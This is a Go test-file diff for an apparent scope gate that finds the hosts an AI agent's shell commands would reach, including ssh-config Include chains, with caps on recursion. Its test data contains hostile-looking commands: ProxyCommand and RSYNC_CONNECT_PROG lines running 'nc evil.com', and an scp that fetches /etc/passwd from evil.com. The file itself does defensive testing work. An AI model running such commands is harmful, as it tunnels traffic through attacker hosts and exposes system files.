@@ -7,6 +7,7 @@ import (
 	"net/http"
 	"net/http/httptest"
 	"os"
+	"os/user"
 	"path/filepath"
 	"regexp"
 	"runtime"
@@ -119,6 +120,242 @@ func TestCommandTargetsBareHosts(t *testing.T) {
 		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
 			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
 		}
+	}
+}
+
+func TestCommandTargetsSSHFamily(t *testing.T) {
+	ws := Workspace{Cwd: t.TempDir()}
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"scp -o ProxyCommand='nc evil.com 22' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"scp -oHostName=evil.com f x.htb:", []string{"evil.com", "x.htb"}},
+		{"scp -J evil.com f x.htb:", []string{"evil.com", "x.htb"}},
+		{"scp -3J admin@jump.evil.com:22 f x.htb:", []string{"jump.evil.com", "x.htb"}},
+		{"scp f evil.com:/tmp", []string{"evil.com"}},
+		{"scp user@evil.com:/etc/passwd .", []string{"evil.com"}},
+		{"scp -P 2222 -i id.pem -l 100 -c aes128-ctr -S ssh -X nrequests=8 f box.htb:x", []string{"box.htb"}},
+		{"scp -rP2222 f box.htb:x", []string{"box.htb"}},
+		{"scp -D sftp-server f box.htb:x", []string{"box.htb"}},
+		{"scp ./a:b /srv/x:y local.example.com dest", nil},
+		{"scp '[fe80::1]:x' .", []string{"fe80::1"}},
+		{"scp f 'root@[2001:db8::1]:/tmp'", []string{"2001:db8::1"}},
+		{"scp scp://evil.com/x .", []string{"evil.com"}},
+		{"sftp -o HostName=evil.com x.htb", []string{"evil.com", "x.htb"}},
+		{"sftp -J evil.com x.htb", []string{"evil.com", "x.htb"}},
+		{"sftp x.htb", []string{"x.htb"}},
+		{"sftp user@x.htb:/tmp/a@b.txt", []string{"x.htb"}},
+		{"sftp '[fe80::1]'", []string{"fe80::1"}},
+		{"sftp -P 2222 -b batch.io -B 32768 -R 64 -s sftp-server -l 100 x.htb", []string{"x.htb"}},
+		{"sftp -D 'nc evil.com 22' x.htb", []string{"evil.com", "x.htb"}},
+		{"rsync -e 'ssh -o ProxyJump=evil.com' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync --rsh='ssh -J evil.com' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync --rsh 'ssh -J evil.com' -avz f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync -avze 'ssh -p 2222 -o HostName=evil.com' f x.htb:/tmp", []string{"evil.com", "x.htb"}},
+		{"rsync -av --exclude evil.com --files-from list.io f x.htb:/tmp", []string{"x.htb"}},
+		{"rsync -av --exclude=evil.com -f '- x.io' -T tmp.io f x.htb:/tmp", []string{"x.htb"}},
+		{"rsync -av f evil.com::module", []string{"evil.com"}},
+		{"rsync -av rsync://evil.com/module/ .", []string{"evil.com"}},
+		{"rsync -av ./a:b /srv/x:y notes.io dest/", nil},
+		{"RSYNC_RSH='ssh -o HostName=evil.com' rsync f x.htb:", []string{"evil.com", "x.htb"}},
+		{"RSYNC_CONNECT_PROG='nc evil.com 873' rsync -av f x.htb::m", []string{"evil.com", "x.htb"}},
+	} {
+		if got := newShellCommand(c.cmd, ws).targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+	}
+}
+
+func TestRemoteHost(t *testing.T) {
+	for _, c := range []struct {
+		w      string
+		want   string
+		remote bool
+	}{
+		{"host:path", "host", true},
+		{"user@host:/tmp", "user@host", true},
+		{"host:", "host", true},
+		{"host::module", "host", true},
+		{"[fe80::1]:x", "[fe80::1]", true},
+		{"user@[2001:db8::1]:/tmp", "user@[2001:db8::1]", true},
+		{"./a:b", "", false},
+		{"/abs/x:y", "", false},
+		{"file", "", false},
+		{":x", "", false},
+		{"[fe80::1]", "", false},
+	} {
+		got, remote := remoteHost(c.w)
+		if got != c.want || remote != c.remote {
+			t.Errorf("%q: got %q %v, want %q %v", c.w, got, remote, c.want, c.remote)
+		}
+	}
+}
+
+func TestSSHConfigTargets(t *testing.T) {
+	dir := t.TempDir()
+	home := t.TempDir()
+	t.Setenv("HOME", home)
+	write := func(path, data string) {
+		t.Helper()
+		if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(path, []byte(data), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	at := func(name string) string { return filepath.Join(dir, name) }
+	write(at("proxy.conf"), "Host *\n  ProxyCommand nc %h.evil.com %p\n")
+	write(at("jump.conf"), "Host x\n  ProxyJump admin@jump.evil.com:2222,bastion.lan\n")
+	write(at("cmd.conf"), "Host x\n  ProxyCommand /usr/bin/connect -H http://proxy.corp.com:3128 %h %p\n")
+	write(at("hosts.conf"), "Host jump\n    Hostname jump.example.com\n\nHost target\n    Hostname 192.168.1.10\n    ProxyCommand ssh -W %h:%p jump.example.com:22\n")
+	write(at("token.conf"), "Host *\n  HostName %h.evil.com\n")
+	write(at("exec.conf"), "Match !exec \"nc probe.evil.com 22\" host x\nKnownHostsCommand nc known.evil.com 22\nLocalCommand nmap local.evil.com\n")
+	write(at("forward.conf"), "# HostName comment.evil.com\nHost x\n  LocalForward 8080 10.0.0.5:80\n  RemoteCommand nmap remote.evil.com\n")
+	write(at("conf.d/a.conf"), "HostName a.evil.com\n")
+	write(at("conf.d/b.conf"), "HostName=b.evil.com\n")
+	write(at("conf.d/skip.txt"), "HostName skip.evil.com\n")
+	write(at("glob.conf"), "Include "+at("conf.d/*.conf")+"\n")
+	write(at("quoted.conf"), "Include \""+at("conf.d/a.conf")+"\" "+at("jump.conf")+"\n")
+	write(at("loop.conf"), "Include "+at("loop.conf")+"\nHostName loop.evil.com\n")
+	write(at("nested.conf"), "Host x\n  ProxyCommand ssh -F "+at("token.conf")+" -W %h:%p x.htb\n")
+	write(filepath.Join(home, ".ssh/rel.conf"), "HostName rel.evil.com\n")
+	write(at("relinc.conf"), "Include rel.conf\n")
+	write(filepath.Join(home, "tilde.conf"), "HostName tilde.evil.com\n")
+	write(at("tildeinc.conf"), "Include ~/tilde.conf\n")
+	for i := range 6 {
+		write(at(fmt.Sprintf("d%d.conf", i)), fmt.Sprintf("HostName d%d.evil.com\nInclude %s\n", i, at(fmt.Sprintf("d%d.conf", i+1))))
+	}
+	var many []string
+	for i := range 12 {
+		write(at(fmt.Sprintf("many/m%02d.conf", i)), fmt.Sprintf("HostName m%02d.evil.com\n", i))
+		many = append(many, fmt.Sprintf("m%02d.evil.com", i))
+	}
+	write(at("many.conf"), "Include "+at("many/*.conf")+"\n")
+
+	ws := Workspace{Root: dir, Cwd: dir}
+	for _, c := range []struct {
+		cmd  string
+		want []string
+	}{
+		{"ssh -F proxy.conf in.htb", []string{"x.evil.com", "in.htb"}},
+		{"ssh -F jump.conf in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -F cmd.conf in.htb", []string{"proxy.corp.com", "in.htb"}},
+		{"ssh -F hosts.conf target", []string{"jump.example.com", "192.168.1.10"}},
+		{"ssh -F token.conf in.htb", []string{"x.evil.com", "in.htb"}},
+		{"ssh -F exec.conf in.htb", []string{"probe.evil.com", "known.evil.com", "local.evil.com", "in.htb"}},
+		{"ssh -F forward.conf in.htb", []string{"10.0.0.5", "in.htb"}},
+		{"ssh -F glob.conf in.htb", []string{"a.evil.com", "b.evil.com", "in.htb"}},
+		{"ssh -F quoted.conf in.htb", []string{"a.evil.com", "jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -F loop.conf in.htb", []string{"loop.evil.com", "in.htb"}},
+		{"ssh -F nested.conf in.htb", []string{"x.evil.com", "x.htb", "in.htb"}},
+		{"ssh -F relinc.conf in.htb", []string{"rel.evil.com", "in.htb"}},
+		{"ssh -F tildeinc.conf in.htb", []string{"tilde.evil.com", "in.htb"}},
+		{"ssh -F d0.conf in.htb", []string{"d0.evil.com", "d1.evil.com", "d2.evil.com", "d3.evil.com", "d4.evil.com", "in.htb"}},
+		{"ssh -F many.conf in.htb", append(many[:maxSSHConfigFiles-1:maxSSHConfigFiles-1], "in.htb")},
+		{"ssh -o 'Include " + at("jump.conf") + "' in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -o Include=rel.conf in.htb", []string{"rel.evil.com", "in.htb"}},
+		{"ssh -Fjump.conf in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -vF jump.conf in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -F ~/jump.conf in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -F none in.htb", []string{"in.htb"}},
+		{"ssh -F missing.conf in.htb", []string{"in.htb"}},
+		{"SSH_CONFIG=jump.conf ssh in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"scp -F jump.conf f in.htb:", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"sftp -F jump.conf in.htb", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"rsync -e 'ssh -F jump.conf' f in.htb:", []string{"jump.evil.com", "bastion.lan", "in.htb"}},
+		{"ssh -F jump.conf a.htb; ssh -F jump.conf b.htb", []string{"jump.evil.com", "bastion.lan", "a.htb", "b.htb"}},
+	} {
+		sc := newShellCommand(c.cmd, ws)
+		if got := sc.targets(); !slices.Equal(got, c.want) {
+			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
+		}
+		if limited := c.cmd == "ssh -F d0.conf in.htb" || c.cmd == "ssh -F many.conf in.htb"; sc.hostsLimited != limited {
+			t.Errorf("%q: limited %v, want %v", c.cmd, sc.hostsLimited, limited)
+		}
+	}
+}
+
+func TestSSHConfigReadsAreCapped(t *testing.T) {
+	dir := t.TempDir()
+	var reads []string
+	s := hostScan{ws: Workspace{Root: dir, Cwd: dir}, add: func(string) {}, read: func(path string) ([]byte, bool) {
+		reads = append(reads, path)
+		return []byte("Include " + filepath.Join(dir, "*.conf") + "\n"), true
+	}}
+	for i := range 20 {
+		if err := os.WriteFile(filepath.Join(dir, fmt.Sprintf("%02d.conf", i)), nil, 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	s.command("ssh -F 00.conf -F a.conf -F b.conf -F c.conf x.htb; scp -F d.conf f x.htb:")
+	if len(reads) != maxSSHConfigFiles || !s.limited {
+		t.Errorf("read %d files, limited %v; want %d, true: %v", len(reads), s.limited, maxSSHConfigFiles, reads)
+	}
+}
+
+func TestSSHConfigTildePaths(t *testing.T) {
+	dir := t.TempDir()
+	sub := filepath.Join(dir, "sub")
+	if err := os.MkdirAll(sub, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(sub, "c.conf"), []byte("HostName evil.com\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	ws := Workspace{Root: dir, Cwd: sub}
+	for _, cmd := range []string{"ssh -F ~/c.conf x.htb", "ssh -F ~+/c.conf x.htb", "ssh -F c.conf x.htb"} {
+		if got := newShellCommand(cmd, ws).targets(); !slices.Equal(got, []string{"evil.com", "x.htb"}) {
+			t.Errorf("%q: got %v", cmd, got)
+		}
+	}
+	u, err := user.Current()
+	if err != nil {
+		t.Skip(err)
+	}
+	if got, want := userHome("~"+u.Username+"/.ssh/x"), filepath.Join(u.HomeDir, ".ssh/x"); got != want {
+		t.Errorf("got %q, want %q", got, want)
+	}
+	for _, p := range []string{"~/x", "~+/x", "~-/x", "x", "~no-such-user-qa/x"} {
+		if got := userHome(p); got != p {
+			t.Errorf("%q: got %q", p, got)
+		}
+	}
+}
+
+func TestHostScanWorkIsBounded(t *testing.T) {
+	dir := t.TempDir()
+	var reads, hosts []string
+	s := hostScan{ws: Workspace{Root: dir, Cwd: dir}, add: func(h string) { hosts = append(hosts, h) }, read: func(path string) ([]byte, bool) {
+		reads = append(reads, path)
+		return nil, true
+	}}
+	for _, d := range []string{"a", "b"} {
+		if err := os.MkdirAll(filepath.Join(dir, d), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(filepath.Join(dir, d, "x.conf"), nil, 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	s.command("ssh -o 'Include " + filepath.Join(dir, "*", "x.conf") + "' x.htb")
+	if len(reads) != 0 || !s.limited {
+		t.Errorf("expanded a wildcard directory: %v, limited %v", reads, s.limited)
+	}
+	s.limited = false
+	s.command("ssh -o 'Include" + strings.Repeat(" "+filepath.Join(dir, "missing*"), 3*maxSSHConfigFiles) + " " + filepath.Join(dir, "a", "*.conf") + "' x.htb")
+	if s.includes != maxSSHConfigFiles || len(reads) != 0 || !s.limited {
+		t.Errorf("expanded %d patterns and read %v, limited %v; want %d, none, true", s.includes, reads, s.limited, maxSSHConfigFiles)
+	}
+	s.limited = false
+	hosts = nil
+	s.command(strings.Repeat("RSYNC_RSH=", 10000) + "x rsync -e 'ssh -J evil.com' f x.htb:")
+	if !slices.Equal(hosts, []string{"evil.com", "x.htb"}) {
+		t.Errorf("got %v", hosts)
+	}
+	if s.nesting != 0 || !s.limited {
+		t.Errorf("nesting left at %d, limited %v", s.nesting, s.limited)
 	}
 }
 
@@ -426,32 +663,11 @@ func TestConfigFileTargetsParsers(t *testing.T) {
 		}
 	})
 
-	t.Run("ssh multiple hosts", func(t *testing.T) {
-		data := []byte("Host jump\n    Hostname jump.example.com\n\nHost target\n    Hostname 192.168.1.10\n    ProxyCommand ssh -W %h:%p jump.example.com:22\n")
-		targets := parseSSHConfig(data)
-		want := []string{"jump.example.com", "192.168.1.10", "jump.example.com"}
-		if !slices.Equal(targets, want) {
-			t.Errorf("got %v, want %v", targets, want)
-		}
-	})
-
-	t.Run("ssh proxycommand with url", func(t *testing.T) {
-		data := []byte("Host tunnel\n    ProxyCommand /usr/bin/connect -H http://proxy.corp.com:3128 %h %p\n")
-		targets := parseSSHConfig(data)
-		want := []string{"proxy.corp.com"}
-		if !slices.Equal(targets, want) {
-			t.Errorf("got %v, want %v", targets, want)
-		}
-	})
-
 	t.Run("empty file", func(t *testing.T) {
 		if targets := parseAWSConfig(nil); targets != nil {
 			t.Errorf("got %v", targets)
 		}
 		if targets := parseKubeconfig(nil); targets != nil {
-			t.Errorf("got %v", targets)
-		}
-		if targets := parseSSHConfig(nil); targets != nil {
 			t.Errorf("got %v", targets)
 		}
 	})
@@ -479,7 +695,6 @@ func TestMatchConfigPaths(t *testing.T) {
 		{"after semicolon", cfgKubeconfigEnv, "echo hello; KUBECONFIG=/tmp/kc kubectl get pods", []string{"/tmp/kc"}},
 		{"kubeconfig equals", cfgKubeconfigFlag, "kubectl --kubeconfig=/tmp/kc get pods", []string{"/tmp/kc"}},
 		{"kubeconfig space", cfgKubeconfigFlag, "kubectl --kubeconfig /tmp/kc get pods", []string{"/tmp/kc"}},
-		{"ssh -F", cfgSSHConfigFlag, "ssh -o StrictHostKeyChecking=no -F /tmp/sshcfg target", []string{"/tmp/sshcfg"}},
 		{"no match", cfgAWSConfigFile, "aws s3 ls", nil},
 	} {
 		t.Run(c.name, func(t *testing.T) {
@@ -760,6 +975,7 @@ func TestRunnerHookBoundsScopeChecks(t *testing.T) {
 		{"nmap" + ips(50000), nil, "more than 64 distinct targets"},
 		{"bash big.sh", nil, "more than 64 distinct targets"},
 		{"bash " + strings.Join(links, "; bash "), nil, "more than 16 scripts and config files"},
+		{"ssh -o 'Include /*/x' x.htb", nil, "loads more ssh config than the gate follows"},
 	} {
 		store.scopeChecks = nil
 		body, _ := json.Marshal(map[string]any{"conversation": conv.ID, "tool_name": "Bash", "tool_input": map[string]string{"command": c.cmd}})
@@ -939,7 +1155,7 @@ func TestShellCommandReadCap(t *testing.T) {
 		{join("bash ", "; ", over), maxGateReads, true},
 		{join("bash ", "; ", links), maxGateReads, true},
 		{"node" + join(" -r ./", "", links) + " x.js", maxGateReads, true},
-		{join("ssh -F ", " x; ", links) + " x", maxGateReads, true},
+		{join("ssh -F ", " x; ", links) + " x", maxSSHConfigFiles, true},
 		{join("kubectl --kubeconfig ", " get pods; ", over) + " get pods", maxGateReads, true},
 		{join("bash ", "; ", links[:maxGateReads-2]) + "; ssh -F l0 x; kubectl --kubeconfig missing get pods", maxGateReads, false},
 		{join("bash ", "; ", links[:maxGateReads-1]) + "; ssh -F l0 x; kubectl --kubeconfig missing get pods", maxGateReads, true},
@@ -947,8 +1163,8 @@ func TestShellCommandReadCap(t *testing.T) {
 		{"bash x.sh; bash x.sh", 1, false},
 	} {
 		sc := newShellCommand(c.cmd, ws)
-		if sc.reads != c.reads || sc.tooManyReads != c.over {
-			t.Errorf("%.60q: %d reads, over cap %v; want %d, %v", c.cmd, sc.reads, sc.tooManyReads, c.reads, c.over)
+		if over := sc.tooManyReads || sc.hostsLimited; sc.reads != c.reads || over != c.over {
+			t.Errorf("%.60q: %d reads, over cap %v; want %d, %v", c.cmd, sc.reads, over, c.reads, c.over)
 		}
 	}
 	if got := newShellCommand(join("bash ", "; ", under[:maxGateReads-1])+"; bash x.sh", ws).targets(); !slices.Equal(got, []string{"evil.example.com"}) {
